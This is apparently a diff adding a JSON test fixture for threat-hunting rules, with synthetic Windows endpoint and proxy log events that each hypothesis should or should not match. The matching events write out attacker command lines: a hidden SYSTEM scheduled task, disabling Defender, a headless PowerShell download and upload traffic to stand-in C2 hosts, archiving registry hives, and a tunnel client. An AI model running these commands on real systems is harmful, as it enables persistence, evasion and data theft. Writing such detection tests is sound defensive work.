@@ -1,0 +1,565 @@
+{
+ "H1": {
+  "hit": [
+   {
+    "name": "bin.exe relaunched from a backup vendor folder",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "bin.exe",
+      "process.executable": "C:\\ProgramData\\ArcserveUDP\\bin.exe",
+      "process.command_line": "\"C:\\ProgramData\\ArcserveUDP\\bin.exe\"",
+      "process.parent.name": "powershell.exe"
+     }
+    ]
+   },
+   {
+    "name": "changepk.exe in a three digit profile folder",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "changepk.exe",
+      "process.executable": "C:\\Users\\ana\\251\\changepk.exe",
+      "process.command_line": "\"C:\\Users\\ana\\251\\changepk.exe\"",
+      "process.parent.name": "powershell.exe"
+     }
+    ]
+   },
+   {
+    "name": "WerFaultSecure renamed and copied to the profile",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "ResilientStorageCoordinator.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\Storage\\ResilientStorageCoordinator.exe",
+      "process.command_line": "ResilientStorageCoordinator.exe",
+      "process.parent.name": "explorer.exe",
+      "process.pe.original_file_name": "WerFaultSecure.exe"
+     }
+    ],
+    "esql_only": true
+   }
+  ],
+  "miss": [
+   {
+    "name": "Windows binaries in System32",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "changepk.exe",
+      "process.executable": "C:\\Windows\\System32\\changepk.exe",
+      "process.command_line": "C:\\Windows\\System32\\changepk.exe",
+      "process.parent.name": "svchost.exe"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "WerFaultSecure.exe",
+      "process.executable": "C:\\Windows\\System32\\WerFaultSecure.exe",
+      "process.command_line": "C:\\Windows\\System32\\WerFaultSecure.exe -u -p 4120",
+      "process.parent.name": "svchost.exe",
+      "process.pe.original_file_name": "WerFaultSecure.exe"
+     }
+    ]
+   },
+   {
+    "name": "anti-spyware product installed in Program Files",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "bin.exe",
+      "process.executable": "C:\\Program Files\\NETGATE\\Spy Emergency\\bin.exe",
+      "process.command_line": "\"C:\\Program Files\\NETGATE\\Spy Emergency\\bin.exe\"",
+      "process.parent.name": "explorer.exe"
+     }
+    ]
+   }
+  ]
+ },
+ "H2": {
+  "hit": [
+   {
+    "name": "bin.exe loads cpulib.dll from the extracted archive",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.library-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "bin.exe",
+      "process.executable": "C:\\Users\\ana\\251\\bin.exe",
+      "dll.name": "cpulib.dll",
+      "dll.path": "C:\\Users\\ana\\251\\cpulib.dll",
+      "file.path": "C:\\Users\\ana\\251\\cpulib.dll"
+     }
+    ]
+   },
+   {
+    "name": "changepk.exe loads slc.dll from ProgramData",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.library-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "changepk.exe",
+      "process.executable": "C:\\ProgramData\\CommvaultCompleteBackup\\changepk.exe",
+      "dll.name": "slc.dll",
+      "dll.path": "C:\\ProgramData\\CommvaultCompleteBackup\\slc.dll",
+      "file.path": "C:\\ProgramData\\CommvaultCompleteBackup\\slc.dll"
+     }
+    ]
+   },
+   {
+    "name": "faultrep.dll with a copied Microsoft signature",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.library-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "werfaultsecure.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\wer\\werfaultsecure.exe",
+      "dll.name": "faultrep.dll",
+      "dll.path": "C:\\Users\\ana\\AppData\\Local\\wer\\faultrep.dll",
+      "dll.code_signature.subject_name": "Microsoft Windows",
+      "dll.code_signature.trusted": false,
+      "file.path": "C:\\Users\\ana\\AppData\\Local\\wer\\faultrep.dll"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "product loads its own library from Program Files",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.library-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "bin.exe",
+      "process.executable": "C:\\Program Files\\NETGATE\\Spy Emergency\\bin.exe",
+      "dll.name": "cpulib.dll",
+      "dll.path": "C:\\Program Files\\NETGATE\\Spy Emergency\\cpulib.dll",
+      "file.path": "C:\\Program Files\\NETGATE\\Spy Emergency\\cpulib.dll"
+     }
+    ]
+   },
+   {
+    "name": "changepk.exe loads the real slc.dll",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.library-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "changepk.exe",
+      "process.executable": "C:\\Windows\\System32\\changepk.exe",
+      "dll.name": "slc.dll",
+      "dll.path": "C:\\Windows\\System32\\slc.dll",
+      "dll.code_signature.subject_name": "Microsoft Windows",
+      "dll.code_signature.trusted": true,
+      "file.path": "C:\\Windows\\System32\\slc.dll"
+     }
+    ]
+   }
+  ]
+ },
+ "H3": {
+  "hit": [
+   {
+    "name": "bitmap tasking poll",
+    "events": [
+     {
+      "_index": "logs-zscaler_zia.web-*",
+      "source.ip": "10.1.2.3",
+      "url.domain": "c2.example.test",
+      "url.path": "/photo/7135e58a-1c2d-4e5f-8a9b-0c1d2e3f4a5b.bmp",
+      "http.request.method": "GET",
+      "user_agent.original": "Mozilla/5.0"
+     }
+    ]
+   },
+   {
+    "name": "bitmap upload of stolen data",
+    "events": [
+     {
+      "_index": "logs-zscaler_zia.web-*",
+      "source.ip": "10.1.2.3",
+      "url.domain": "c2.example.test",
+      "url.path": "/photo/upload/office/7135e58a-1c2d-4e5f-8a9b-0c1d2e3f4a5b",
+      "http.request.method": "POST",
+      "user_agent.original": "Mozilla/5.0",
+      "http.request.mime_type": "image/bmp"
+     }
+    ]
+   },
+   {
+    "name": "delivery request with the domain name",
+    "events": [
+     {
+      "_index": "logs-zscaler_zia.web-*",
+      "source.ip": "10.1.2.3",
+      "url.domain": "c2.example.test",
+      "url.path": "/get_verify",
+      "http.request.method": "GET",
+      "user_agent.original": "Mozilla/5.0",
+      "url.query": "i=7812&a=example&b=True"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "ordinary image and verify pages",
+    "events": [
+     {
+      "_index": "logs-zscaler_zia.web-*",
+      "source.ip": "10.1.2.3",
+      "url.domain": "www.example.test",
+      "url.path": "/photos/2026/team.jpg",
+      "http.request.method": "GET",
+      "user_agent.original": "Mozilla/5.0"
+     },
+     {
+      "_index": "logs-zscaler_zia.web-*",
+      "source.ip": "10.1.2.3",
+      "url.domain": "www.example.test",
+      "url.path": "/verify",
+      "http.request.method": "GET",
+      "user_agent.original": "Mozilla/5.0",
+      "url.query": "token=abc"
+     },
+     {
+      "_index": "logs-zscaler_zia.web-*",
+      "source.ip": "10.1.2.3",
+      "url.domain": "www.example.test",
+      "url.path": "/upload/avatar",
+      "http.request.method": "POST",
+      "user_agent.original": "Mozilla/5.0",
+      "http.request.mime_type": "image/png"
+     }
+    ]
+   }
+  ]
+ },
+ "H4": {
+  "hit": [
+   {
+    "name": "backup vendor folder hidden",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "attrib.exe",
+      "process.executable": "C:\\Windows\\System32\\attrib.exe",
+      "process.command_line": "attrib  +h +s C:\\ProgramData\\ArcserveUDP",
+      "process.parent.name": "powershell.exe"
+     }
+    ]
+   },
+   {
+    "name": "hourly SYSTEM task with a backup product name",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "schtasks.exe",
+      "process.executable": "C:\\Windows\\System32\\schtasks.exe",
+      "process.command_line": "schtasks /create /tn ArcserveUDP /tr C:\\ProgramData\\ArcserveUDP\\bin.exe /sc minute /mo 60 /ru SYSTEM /f",
+      "process.parent.name": "powershell.exe"
+     }
+    ]
+   },
+   {
+    "name": "Run value starting bin.exe from the profile",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.registry-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "powershell.exe",
+      "registry.path": "HKEY_USERS\\S-1-5-21-1000\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\snowflake",
+      "registry.data.strings": [
+       "C:\\Users\\ana\\251\\bin.exe"
+      ]
+     }
+    ],
+    "esql_only": true
+   }
+  ],
+  "miss": [
+   {
+    "name": "normal hidden file, update task and Run value",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "attrib.exe",
+      "process.executable": "C:\\Windows\\System32\\attrib.exe",
+      "process.command_line": "attrib +h +s C:\\Users\\ana\\desktop.ini",
+      "process.parent.name": "cmd.exe"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "schtasks.exe",
+      "process.executable": "C:\\Windows\\System32\\schtasks.exe",
+      "process.command_line": "schtasks /create /tn GoogleUpdateTaskMachineUA /tr \"C:\\Program Files\\Google\\Update\\GoogleUpdate.exe\" /sc hourly /ru SYSTEM",
+      "process.parent.name": "msiexec.exe"
+     },
+     {
+      "_index": "logs-endpoint.events.registry-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "explorer.exe",
+      "registry.path": "HKEY_USERS\\S-1-5-21-1000\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDrive",
+      "registry.data.strings": [
+       "\"C:\\Users\\ana\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe\" /background"
+      ]
+     }
+    ]
+   }
+  ]
+ },
+ "H5": {
+  "hit": [
+   {
+    "name": "task script renamed before it runs",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "bin.exe",
+      "event.action": "rename",
+      "file.name": "40213756.txt.ps1",
+      "file.path": "C:\\ProgramData\\ArcserveUDP\\40213756.txt.ps1"
+     }
+    ]
+   },
+   {
+    "name": "PowerShell runs the task",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "SYSTEM",
+      "process.name": "powershell.exe",
+      "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "process.command_line": "powershell.exe -ep bypass -f C:\\ProgramData\\ArcserveUDP\\40213756.txt.ps1",
+      "process.parent.name": "bin.exe"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "eight digit text file and a normal script",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "excel.exe",
+      "event.action": "creation",
+      "file.name": "20261216.txt",
+      "file.path": "C:\\Users\\ana\\Documents\\20261216.txt"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "SYSTEM",
+      "process.name": "powershell.exe",
+      "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "process.command_line": "powershell.exe -f C:\\Scripts\\backup.ps1",
+      "process.parent.name": "svchost.exe"
+     }
+    ]
+   }
+  ]
+ },
+ "H6": {
+  "hit": [
+   {
+    "name": "Python tunnel client",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "pythonw.exe",
+      "process.executable": "C:\\Users\\Public\\python\\pythonw.exe",
+      "process.command_line": "C:\\Users\\Public\\python\\pythonw.exe C:\\Users\\Public\\python\\client.py --server tunnel.example.test --port 443 --uuid 7135e58a-1c2d-4e5f-8a9b-0c1d2e3f4a5b",
+      "process.parent.name": "powershell.exe"
+     }
+    ]
+   },
+   {
+    "name": "hives archived for upload",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "SYSTEM",
+      "process.name": "powershell.exe",
+      "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "process.command_line": "powershell.exe -c Compress-Archive -Path \"C:\\Users\\Public\\*.hive\" -DestinationPath \"C:\\Users\\Public\\123.zip\"",
+      "process.parent.name": "bin.exe"
+     }
+    ]
+   },
+   {
+    "name": "Defender turned off",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "Administrator",
+      "process.name": "reg.exe",
+      "process.executable": "C:\\Windows\\System32\\reg.exe",
+      "process.command_line": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\" /v DisableAntiSpyware /t REG_DWORD /d 1 /f",
+      "process.parent.name": "powershell.exe"
+     }
+    ]
+   },
+   {
+    "name": "headless PowerShell download",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "conhost.exe",
+      "process.executable": "C:\\Windows\\System32\\conhost.exe",
+      "process.command_line": "conhost --headless powershell -c \"iwr -Uri https://example.test/get_verify?i=7812 -OutF C:\\Users\\ana\\251.zip -UseB\"",
+      "process.parent.name": "powershell.exe"
+     }
+    ]
+   },
+   {
+    "name": "domain trust listing",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "nltest.exe",
+      "process.executable": "C:\\Windows\\System32\\nltest.exe",
+      "process.command_line": "nltest /domain_trusts",
+      "process.parent.name": "powershell.exe"
+     }
+    ],
+    "esql_only": true
+   }
+  ],
+  "miss": [
+   {
+    "name": "developer and admin work",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "python.exe",
+      "process.executable": "C:\\Python312\\python.exe",
+      "process.command_line": "python.exe C:\\dev\\site\\manage.py runserver",
+      "process.parent.name": "cmd.exe"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "Administrator",
+      "process.name": "reg.exe",
+      "process.executable": "C:\\Windows\\System32\\reg.exe",
+      "process.command_line": "reg add \"HKLM\\SOFTWARE\\Policies\\Google\\Chrome\" /v HomepageLocation /t REG_SZ /d https://intranet.example.test /f",
+      "process.parent.name": "cmd.exe"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "curl.exe",
+      "process.executable": "C:\\Windows\\System32\\curl.exe",
+      "process.command_line": "curl.exe -o setup.exe https://download.example.test/setup.exe",
+      "process.parent.name": "cmd.exe"
+     }
+    ]
+   }
+  ]
+ },
+ "H7": {
+  "hit": [
+   {
+    "name": "DNS lookup of a C2 node",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "ws1",
+      "process.name": "bin.exe",
+      "dns.question.name": "@refang:externalfavicons[.]online"
+     }
+    ]
+   },
+   {
+    "name": "forum profile used as a dead drop",
+    "events": [
+     {
+      "_index": "logs-zscaler_zia.web-*",
+      "source.ip": "10.1.2.3",
+      "url.domain": "@refang:www[.]webmastersun[.]com",
+      "url.path": "/members/joseph-gordon.170884/"
+     }
+    ]
+   },
+   {
+    "name": "trojanised cpulib.dll loaded",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.library-*",
+      "host.name": "ws1",
+      "process.name": "bin.exe",
+      "dll.name": "cpulib.dll",
+      "dll.hash.sha256": "07e74d98e8f3e5e6757d537bb3d0a8fd3410f8956d3b20b561f56b3c166d9b45"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "similar names, another profile and the clean host binary",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "ws1",
+      "process.name": "chrome.exe",
+      "dns.question.name": "@refang:catimages[.]online"
+     },
+     {
+      "_index": "logs-zscaler_zia.web-*",
+      "source.ip": "10.1.2.3",
+      "url.domain": "@refang:www[.]webmastersun[.]com",
+      "url.path": "/members/someone.12345/"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "process.name": "bin.exe",
+      "process.hash.sha256": "2e9bc1f375a9ef303c034cb02b3c0365c8099c363c5369c1e5604afa3f74735e"
+     }
+    ]
+   }
+  ]
+ }
+}
